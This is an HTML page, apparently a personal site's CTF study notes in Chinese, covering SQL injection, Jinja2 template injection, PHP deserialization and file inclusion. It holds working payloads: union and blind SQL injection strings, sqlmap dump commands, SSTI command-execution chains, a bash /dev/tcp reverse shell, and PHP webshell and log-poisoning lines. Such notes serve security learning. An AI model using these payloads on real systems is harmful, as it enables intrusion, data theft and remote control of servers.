@@ -1,0 +1,675 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CTF笔记 - 闪烁十三</title>
+    <style>
+        :root {
+            --bg: #fcfaf7;
+            --bg-card: #ffffff;
+            --text: #1e1b2e;
+            --text-muted: #6b6778;
+            --border: #e8e3dc;
+            --accent: #059669;
+            --accent-light: #ecfdf5;
+            --radius: 12px;
+            --radius-sm: 8px;
+            --shadow-sm: 0 1px 2px rgba(0,0,0,0.04);
+            --shadow-md: 0 4px 16px rgba(0,0,0,0.08);
+            --shadow-lg: 0 8px 32px rgba(0,0,0,0.12);
+            --font: "PingFang SC", "Microsoft YaHei", "Helvetica Neue", -apple-system, BlinkMacSystemFont, sans-serif;
+        }
+
+        *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+        body {
+            background: var(--bg);
+            background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='80' height='28'%3E%3Crect x='5' y='6' width='6' height='16' rx='1' fill='%23059669' opacity='.05'/%3E%3Crect x='18' y='6' width='16' height='3' rx='1' fill='%23059669' opacity='.05'/%3E%3Crect x='42' y='6' width='10' height='3' rx='1' fill='%23059669' opacity='.05'/%3E%3Crect x='5' y='20' width='12' height='3' rx='1' fill='%23059669' opacity='.035'/%3E%3Crect x='22' y='20' width='20' height='3' rx='1' fill='%23059669' opacity='.035'/%3E%3C/svg%3E"),
+                              radial-gradient(circle at 30% 10%, rgba(5,150,105,0.04) 0%, transparent 50%),
+                              radial-gradient(circle at 70% 50%, rgba(5,150,105,0.02) 0%, transparent 50%);
+            color: var(--text);
+            font-family: var(--font);
+            -webkit-font-smoothing: antialiased;
+            line-height: 1.6;
+            min-height: 100vh;
+        }
+
+        a { color: inherit; text-decoration: none; }
+
+        .top-bar {
+            height: 3px;
+            background: linear-gradient(90deg, #059669, #10b981, #34d399);
+        }
+
+        nav {
+            max-width: 1120px;
+            margin: 0 auto;
+            padding: 24px 28px 0;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+
+        .brand {
+            font-size: 20px;
+            font-weight: 800;
+            letter-spacing: -0.5px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .brand .dot {
+            width: 8px; height: 8px; border-radius: 50%;
+            background: var(--accent);
+            box-shadow: 0 0 8px rgba(5,150,105,0.5);
+        }
+
+        .nav-links {
+            display: flex; gap: 4px;
+            background: var(--bg-card);
+            border: 1px solid var(--border);
+            border-radius: 100px; padding: 4px;
+            box-shadow: var(--shadow-sm);
+        }
+
+        .nav-links a {
+            padding: 7px 18px; border-radius: 100px;
+            font-size: 14px; font-weight: 500;
+            color: var(--text-muted);
+            transition: all 0.2s ease;
+        }
+
+        .nav-links a:hover { color: var(--text); }
+
+        .nav-links a.on {
+            color: #fff; background: var(--accent);
+            box-shadow: 0 2px 8px rgba(5,150,105,0.3);
+        }
+
+        /* 页面头部 */
+        .page-header {
+            max-width: 1120px;
+            margin: 0 auto;
+            padding: 32px 28px 28px;
+        }
+
+        .page-header h1 {
+            font-size: 28px;
+            font-weight: 800;
+            letter-spacing: -1px;
+            background: linear-gradient(135deg, var(--text) 0%, #059669 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+        }
+
+        .page-header .subtitle {
+            font-size: 14px;
+            color: var(--text-muted);
+            margin-top: 6px;
+        }
+
+        /* 统计条 */
+        .stats {
+            max-width: 1120px;
+            margin: 0 auto;
+            padding: 0 28px 20px;
+            display: flex;
+            gap: 28px;
+            flex-wrap: wrap;
+        }
+
+        .stat-item {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            font-size: 13px;
+            color: var(--text-muted);
+        }
+
+        .stat-item .num {
+            font-size: 20px;
+            font-weight: 800;
+            color: var(--accent);
+        }
+
+        /* 笔记网格 */
+        .notes-grid {
+            max-width: 1120px;
+            margin: 0 auto;
+            padding: 0 28px 80px;
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 20px;
+        }
+
+        .note-card {
+            background: var(--bg-card);
+            border: 1px solid var(--border);
+            border-radius: var(--radius);
+            overflow: hidden;
+            transition: all 0.35s cubic-bezier(0.25, 0.46, 0.45, 0.94);
+            box-shadow: var(--shadow-sm);
+        }
+
+        .note-card:hover {
+            transform: translateY(-4px);
+            box-shadow: var(--shadow-lg);
+            border-color: #6ee7b7;
+        }
+
+        .note-card .card-top {
+            padding: 28px 28px 0;
+        }
+
+        .note-card .icon-row {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            margin-bottom: 14px;
+        }
+
+        .note-card .icon-circle {
+            width: 44px;
+            height: 44px;
+            border-radius: var(--radius-sm);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 22px;
+            flex-shrink: 0;
+        }
+
+        .note-card:nth-child(1) .icon-circle { background: #fef2f2; }
+        .note-card:nth-child(2) .icon-circle { background: #fefce8; }
+        .note-card:nth-child(3) .icon-circle { background: #eff6ff; }
+        .note-card:nth-child(4) .icon-circle { background: #f5f3ff; }
+
+        .note-card h2 {
+            font-size: 20px;
+            font-weight: 700;
+            letter-spacing: -0.5px;
+        }
+
+        .note-card .card-desc {
+            font-size: 13px;
+            color: var(--text-muted);
+            line-height: 1.7;
+            margin-bottom: 16px;
+        }
+
+        /* 标签 */
+        .tag-row {
+            display: flex;
+            gap: 8px;
+            flex-wrap: wrap;
+            margin-bottom: 20px;
+        }
+
+        .tag {
+            font-size: 11px;
+            padding: 4px 12px;
+            border-radius: 100px;
+            font-weight: 600;
+            letter-spacing: 0.3px;
+        }
+
+        .tag-red { background: #fef2f2; color: #dc2626; }
+        .tag-yellow { background: #fefce8; color: #ca8a04; }
+        .tag-blue { background: #eff6ff; color: #2563eb; }
+        .tag-purple { background: #f5f3ff; color: #7c3aed; }
+        .tag-green { background: #ecfdf5; color: #059669; }
+        .tag-orange { background: #fff7ed; color: #ea580c; }
+        .tag-pink { background: #fdf2f8; color: #db2777; }
+
+        /* 展开区 */
+        .note-card details {
+            border-top: 1px solid var(--border);
+        }
+
+        .note-card details summary {
+            padding: 14px 28px;
+            font-size: 13px;
+            font-weight: 600;
+            color: var(--accent);
+            cursor: pointer;
+            user-select: none;
+            transition: color 0.15s;
+            list-style: none;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+        }
+
+        .note-card details summary::before {
+            content: '▸';
+            display: inline-block;
+            transition: transform 0.2s ease;
+            font-size: 10px;
+        }
+
+        .note-card details[open] summary::before {
+            transform: rotate(90deg);
+        }
+
+        .note-card details summary:hover {
+            color: #047857;
+        }
+
+        .detail-content {
+            padding: 0 28px 24px;
+        }
+
+        .detail-content h4 {
+            font-size: 13px;
+            font-weight: 700;
+            color: var(--text);
+            margin: 18px 0 8px;
+            padding-left: 10px;
+            border-left: 3px solid var(--accent);
+        }
+
+        .detail-content h4:first-child { margin-top: 0; }
+
+        .detail-content p, .detail-content li {
+            font-size: 13px;
+            color: var(--text-muted);
+            line-height: 1.8;
+        }
+
+        .detail-content ul {
+            list-style: none;
+            padding: 0;
+        }
+
+        .detail-content ul li::before {
+            content: '•';
+            color: var(--accent);
+            font-weight: bold;
+            margin-right: 8px;
+        }
+
+        /* 代码块 */
+        .code-block {
+            background: #1e1b2e;
+            color: #a5d6ff;
+            border-radius: var(--radius-sm);
+            padding: 14px 16px;
+            margin: 10px 0;
+            font-size: 12px;
+            font-family: "SF Mono", "Fira Code", "Consolas", monospace;
+            line-height: 1.7;
+            overflow-x: auto;
+            white-space: pre-wrap;
+            word-break: break-all;
+        }
+
+        .code-inline {
+            background: #f0fdf4;
+            color: #065f46;
+            padding: 2px 8px;
+            border-radius: 4px;
+            font-size: 12px;
+            font-family: "SF Mono", "Fira Code", "Consolas", monospace;
+        }
+
+        @keyframes fadeUp {
+            from { opacity: 0; transform: translateY(24px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .note-card {
+            animation: fadeUp 0.5s ease-out backwards;
+        }
+        .note-card:nth-child(1) { animation-delay: 0.05s; }
+        .note-card:nth-child(2) { animation-delay: 0.15s; }
+        .note-card:nth-child(3) { animation-delay: 0.25s; }
+        .note-card:nth-child(4) { animation-delay: 0.35s; }
+
+        @media (max-width: 768px) {
+            .notes-grid { grid-template-columns: 1fr; gap: 16px; padding: 0 16px 60px; }
+            nav { padding: 16px 16px 0; flex-direction: column; gap: 14px; }
+            .nav-links a { padding: 6px 14px; font-size: 13px; }
+            .page-header { padding: 24px 16px 20px; }
+            .page-header h1 { font-size: 24px; }
+            .stats { padding: 0 16px 16px; gap: 16px; }
+            .note-card .card-top { padding: 22px 20px 0; }
+            .note-card details summary { padding: 14px 20px; }
+            .detail-content { padding: 0 20px 20px; }
+        }
+
+        @media (max-width: 480px) {
+            .nav-links { gap: 2px; padding: 3px; }
+            .nav-links a { padding: 5px 10px; font-size: 12px; }
+            .note-card h2 { font-size: 17px; }
+        }
+    </style>
+</head>
+<body>
+
+<div class="top-bar"></div>
+
+<nav>
+    <a href="index.html" class="brand">
+        <span class="dot"></span>闪烁十三
+    </a>
+    <div class="nav-links">
+        <a href="index.html">视频</a>
+        <a href="gal.html">旮旯game</a>
+        <a href="xiaoshuo.html">小说</a>
+        <a href="jilao.html">喵喵屋</a>
+        <a href="ctf.html" class="on">CTF</a>
+    </div>
+</nav>
+
+<div class="page-header">
+    <h1>CTF 安全笔记</h1>
+    <p class="subtitle">Web安全方向 — SQL注入 / SSTI / 反序列化 / 文件包含</p>
+</div>
+
+<div class="stats">
+    <div class="stat-item"><span class="num">4</span> 篇笔记</div>
+    <div class="stat-item">🏷 SQL注入 · SSTI · 反序列化 · 文件包含</div>
+    <div class="stat-item">🛠 sqlmap · Fenjing · PHPGGC · BurpSuite</div>
+</div>
+
+<!-- ==================== 笔记卡片 ==================== -->
+
+<div class="notes-grid">
+
+    <!-- 1. SQL注入 -->
+    <div class="note-card">
+        <div class="card-top">
+            <div class="icon-row">
+                <div class="icon-circle">🗄</div>
+                <h2>SQL 注入</h2>
+            </div>
+            <p class="card-desc">将用户输入的数据当做SQL代码执行，通过闭合引号、联合查询、报错注入、布尔盲注、时间盲注等方式窃取数据库信息。</p>
+            <div class="tag-row">
+                <span class="tag tag-red">联合查询</span>
+                <span class="tag tag-yellow">报错注入</span>
+                <span class="tag tag-blue">布尔盲注</span>
+                <span class="tag tag-purple">时间盲注</span>
+                <span class="tag tag-green">堆叠注入</span>
+                <span class="tag tag-orange">sqlmap</span>
+            </div>
+        </div>
+        <details>
+            <summary>查看核心笔记</summary>
+            <div class="detail-content">
+
+                <h4>判断注入点与闭合</h4>
+                <p>先尝试 <span class="code-inline">id=1</span> 正常显示 → 再 <span class="code-inline">and 1=1</span> 正常 → 再 <span class="code-inline">and 1=2</span> 异常，说明存在注入。闭合方式包括单引号、双引号、括号组合等。</p>
+
+                <h4>判断字段数</h4>
+                <div class="code-block">id=1' order by 1 -- qwe'</div>
+                <p>递增数字直到报错，最后一个正常的数字即为字段数。</p>
+
+                <h4>联合查询完整流程</h4>
+                <div class="code-block"># 找显示位
+union select 1,2
+
+# 查库名
+union select 1,database()
+
+# 查表名
+union select 1,table_name from information_schema.tables where table_schema=database() limit 0,1
+
+# 查列名
+union select 1,column_name from information_schema.columns where table_schema=database() and table_name='flag' limit 0,1
+
+# 查数据
+union select 1,flag from flag</div>
+
+                <h4>报错注入 (updatexml)</h4>
+                <div class="code-block">and updatexml(1,concat(0x7e,(select table_name from information_schema.tables where table_schema=database() limit 0,1)),1)</div>
+
+                <h4>布尔盲注</h4>
+                <div class="code-block"># 判断数据库长度
+and length(database())>1 --
+
+# 逐字符判断
+and ascii(substr(database(),1,1))>120 --</div>
+
+                <h4>时间盲注</h4>
+                <div class="code-block">and if(ascii(substr(database(),1,1))>120,0,sleep(3)) --+</div>
+
+                <h4>空格绕过</h4>
+                <p>使用 <span class="code-inline">/**/</span> 替代空格（永远不会失效），也可用括号括起来实现隔断。</p>
+
+                <h4>万能密码 (POST)</h4>
+                <div class="code-block">' or 1=1 #
+a' or true #</div>
+
+                <h4>sqlmap 基础用法</h4>
+                <div class="code-block"># 检测注入点
+sqlmap -u 'http://xx/?id=1'
+
+# 查数据库
+sqlmap -u 'http://xx/?id=1' --dbs
+
+# 查表
+sqlmap -u 'http://xx/?id=1' -D 'security' --tables
+
+# 查字段
+sqlmap -u 'http://xx/?id=1' -D 'security' -T 'users' --columns
+
+# 导出数据
+sqlmap -u 'http://xx/?id=1' -D 'security' -T 'users' --dump
+
+# 自动确认 + Cookie
+sqlmap -u "URL" --cookie="xxx" --level=3 --risk=3 --batch</div>
+            </div>
+        </details>
+    </div>
+
+    <!-- 2. SSTI模板注入 -->
+    <div class="note-card">
+        <div class="card-top">
+            <div class="icon-row">
+                <div class="icon-circle">🧩</div>
+                <h2>SSTI 模板注入</h2>
+            </div>
+            <p class="card-desc">基于Flask/Jinja2的服务器端模板注入漏洞。利用Python继承链，通过<span class="code-inline">__class__</span>、<span class="code-inline">__subclasses__</span>、<span class="code-inline">__globals__</span> 链式调用最终执行系统命令。</p>
+            <div class="tag-row">
+                <span class="tag tag-yellow">Jinja2</span>
+                <span class="tag tag-blue">Flask</span>
+                <span class="tag tag-purple">继承链</span>
+                <span class="tag tag-red">RCE</span>
+                <span class="tag tag-green">绕过WAF</span>
+                <span class="tag tag-orange">反弹Shell</span>
+            </div>
+        </div>
+        <details>
+            <summary>查看核心笔记</summary>
+            <div class="detail-content">
+
+                <h4>判断模板类型</h4>
+                <p>输入 <span class="code-inline">${7*7}</span> 若回显49 → 再输入 <span class="code-inline">a{*comment*}b</span> 若回显ab则为Smarty；否则再试 <span class="code-inline">${"z".join("ab")}</span> 回显azb则为Mako。</p>
+
+                <h4>完整Payload (最常用)</h4>
+                <div class="code-block">{{''.__class__.__base__.__subclasses__()[].__init__.__globals__['os'].popen('cat /flag').read()}}</div>
+
+                <h4>继承链详解</h4>
+                <ul>
+                    <li><span class="code-inline">''.__class__</span> → 获取当前对象的类</li>
+                    <li><span class="code-inline">.__base__</span> → 获取父类 (object)</li>
+                    <li><span class="code-inline">.__subclasses__()</span> → 罗列所有子类</li>
+                    <li><span class="code-inline">.__init__.__globals__</span> → 获取全局函数</li>
+                </ul>
+
+                <h4>常用注入模块</h4>
+                <p>最常用：<span class="code-inline">os._wrap_close</span>（只有一个下划线），通过Python脚本自动查找索引值。</p>
+
+                <h4>Flask内置函数/对象</h4>
+                <div class="code-block"># 通过 url_for 调用 os
+{{url_for.__globals__.os.popen('whoami').read()}}
+
+# 通过 config 调用 os
+{{config.__class__.__init__.__globals__['os'].popen('whoami').read()}}
+
+# 通过 lipsum 调用
+{{lipsum.__globals__.os.popen('ls /').read()}}</div>
+
+                <h4>绕过双括号过滤 ({% %})</h4>
+                <div class="code-block">{% if ''.__class__ %}benben{% endif %}
+{% print(lipsum.__globals__.os.popen('ls').read()) %}</div>
+
+                <h4>绕过下划线 + 引号过滤</h4>
+                <div class="code-block"># 使用 attr() 过滤器 + request 传参
+?name={{(lipsum|attr(request.values.a)).get(request.values.c).popen(request.values.b).read()}}
+&a=__globals__&b=ls /&c=os</div>
+
+                <h4>绕过中括号过滤</h4>
+                <p>使用 <span class="code-inline">__getitem__()</span> 魔术方法，或使用 <span class="code-inline">pop()</span> 方法替代。</p>
+
+                <h4>反弹Shell</h4>
+                <div class="code-block"># Kali监听
+nc -lvvnp 4444
+
+# Payload
+{{config.__class__.__init__.__globals__['os'].popen('bash -c "bash -i >& /dev/tcp/IP/4444 0>&1"').read()}}</div>
+
+                <h4>工具</h4>
+                <ul>
+                    <li><strong>焚靖 (Fenjing)</strong>：绕过WAF全自动攻击 <span class="code-inline">python -m fenjing webui</span></li>
+                    <li><strong>SSTImap</strong>：自动化发现SSTI漏洞 <span class="code-inline">python sstimap.py -u "URL"</span></li>
+                </ul>
+            </div>
+        </details>
+    </div>
+
+    <!-- 3. PHP反序列化 -->
+    <div class="note-card">
+        <div class="card-top">
+            <div class="icon-row">
+                <div class="icon-circle">🔗</div>
+                <h2>PHP 反序列化</h2>
+            </div>
+            <p class="card-desc">利用 <span class="code-inline">unserialize()</span> 函数将可控的字符串还原为对象，触发魔术方法（<span class="code-inline">__destruct</span>、<span class="code-inline">__toString</span>、<span class="code-inline">__wakeup</span> 等）实现代码执行。</p>
+            <div class="tag-row">
+                <span class="tag tag-purple">魔术方法</span>
+                <span class="tag tag-red">RCE</span>
+                <span class="tag tag-blue">字符串逃逸</span>
+                <span class="tag tag-yellow">wakeup绕过</span>
+                <span class="tag tag-green">PHPGGC</span>
+            </div>
+        </div>
+        <details>
+            <summary>查看核心笔记</summary>
+            <div class="detail-content">
+
+                <h4>核心函数</h4>
+                <ul>
+                    <li><span class="code-inline">serialize()</span> — 将对象转换为字符串</li>
+                    <li><span class="code-inline">unserialize()</span> — 将字符串还原为对象（漏洞触发点）</li>
+                </ul>
+
+                <h4>关键魔术方法</h4>
+                <ul>
+                    <li><span class="code-inline">__construct()</span> — new对象时自动调用</li>
+                    <li><span class="code-inline">__destruct()</span> — 对象销毁时自动调用</li>
+                    <li><span class="code-inline">__toString()</span> — 把类当做字符串使用时触发</li>
+                    <li><span class="code-inline">__wakeup()</span> — 反序列化时自动调用</li>
+                    <li><span class="code-inline">__invoke()</span> — 当对象被当做函数调用时触发</li>
+                </ul>
+
+                <h4>__wakeup 绕过</h4>
+                <p>当序列化字符串中的属性个数 <strong>大于</strong> 实际属性个数时，会跳过 <span class="code-inline">__wakeup()</span>。</p>
+                <div class="code-block">O:4:"Name":2:{...}  →  O:4:"Name":3:{...}
+# 将 2 改为大于 2 的数字即可绕过</div>
+
+                <h4>弱比较利用 (==)</h4>
+                <p><span class="code-inline">==</span> 是弱比较（会做类型转换），<span class="code-inline">===</span> 是全等。可利用类型自动转换的特性绕过条件判断。</p>
+
+                <h4>字符串逃逸</h4>
+                <p>当序列化字符串在反序列化前被替换（如fuck→loveu多1字符），可通过精心构造使后面的恶意字符串被"推出"并独立解析。</p>
+
+                <h4>PHPGGC 工具</h4>
+                <p>针对框架/组件的反序列化漏洞一键生成Payload（不适用于原生自写类）。</p>
+
+                <h4>完整利用示例（链式调用）</h4>
+                <div class="code-block">class w22m {
+    public $w00m;
+    public function __construct() {
+        $this->w00m = new w33m();
+    }
+}
+class w33m {
+    public $w00m;
+    public $w22m = 'Getflag';
+    public function __construct() {
+        $this->w00m = new w44m();
+    }
+}
+class w44m {
+    private $admin = 'w44m';
+    protected $passwd = '08067';
+}
+$a = new w22m();
+echo urlencode(serialize($a));</div>
+            </div>
+        </details>
+    </div>
+
+    <!-- 4. 文件包含 -->
+    <div class="note-card">
+        <div class="card-top">
+            <div class="icon-row">
+                <div class="icon-circle">📂</div>
+                <h2>文件包含</h2>
+            </div>
+            <p class="card-desc">利用 <span class="code-inline">include()</span> / <span class="code-inline">require()</span> 等函数包含恶意文件。通过伪协议、日志注入、Session包含等方式读取源码或执行任意代码。</p>
+            <div class="tag-row">
+                <span class="tag tag-blue">伪协议</span>
+                <span class="tag tag-orange">日志包含</span>
+                <span class="tag tag-purple">Session包含</span>
+                <span class="tag tag-red">RCE</span>
+                <span class="tag tag-green">文件读取</span>
+            </div>
+        </div>
+        <details>
+            <summary>查看核心笔记</summary>
+            <div class="detail-content">
+
+                <h4>黑盒判断包含点</h4>
+                <p>URL中出现 <span class="code-inline">path=</span>、<span class="code-inline">dir=</span>、<span class="code-inline">file=</span>、<span class="code-inline">page=</span>、<span class="code-inline">p=</span> 等参数且后面跟着文件名，大概率是文件包含。</p>
+
+                <h4>php://filter 读取源码</h4>
+                <div class="code-block">?file=php://filter/read=convert.base64-encode/resource=flag.php</div>
+
+                <h4>data:// 执行代码</h4>
+                <div class="code-block">?file=data://text/plain,<?php system('ls')?>
+
+# 当php被过滤时，使用base64编码
+?file=data://text/plain;base64,PD9waHAgc3lzdGVtKCdscycpPz4=</div>
+
+                <h4>php://input 写入木马</h4>
+                <div class="code-block"># URL
+?file=php://input
+
+# POST Body
+<?php system('ls');?></div>
+
+                <h4>日志包含 (data/php都过滤后)</h4>
+                <div class="code-block"># 1. 在UA头中写入恶意代码
+User-Agent: <?php system('cat /flag');?>
+
+# 2. 包含日志文件
+?file=/var/log/nginx/access.log</div>
+
+                <h4>Session 包含 (: . 也被过滤)</h4>
+                <p>修改Cookie头生成session文件，同时使用条件竞争不断发包，让session文件包含恶意代码执行。</p>
+
+                <h4>file:// 伪协议</h4>
+                <div class="code-block">?file=file:///flag</div>
+            </div>
+        </details>
+    </div>
+
+</div>
+
+</body>
+</html>
